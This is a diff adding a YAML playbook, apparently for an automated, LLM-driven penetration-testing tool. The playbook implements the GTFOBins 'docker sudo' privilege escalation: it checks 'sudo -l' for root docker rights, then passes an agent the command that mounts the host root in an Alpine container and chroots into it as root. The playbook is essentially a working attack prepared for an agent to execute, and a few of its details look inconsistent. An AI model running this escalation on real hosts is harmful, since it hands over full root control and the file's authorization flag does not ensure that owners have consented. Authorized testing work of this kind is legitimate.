@@ -1,0 +1,30 @@
+id: gtfobins-docker-sudo
+match:
+  goal_type: [post, exploit]
+  asset_type: [service, host]
+  prior_state:
+    - target-authorization-confirmed
+    - os-linux
+notes: "GTFOBins docker sudo escape on authorized {host}. Discovery of sudo docker binary."
+steps:
+  - tool: bash
+    transport: target
+    params:
+      command: |
+        sudo -l 2>/dev/null | grep -E '\(root\).*docker'
+    needs_llm: false
+    timeout_seconds: 30
+    continue_on_error: true
+  - tool: bash
+    params:
+      handoff: planner
+      payload: 'docker sudo escape: sudo docker run -v /:/mnt --rm -it alpine chroot /mnt sh'
+      inverse: 'exit container'
+      objective: 'Authorize docker sudo escape on {host}.'
+    needs_llm: true
+    timeout_seconds: 1
+noise: 3
+entry: code-exec
+produces: [foothold]
+reversible: true
+preconditions: [target-authorization-confirmed, os-linux]
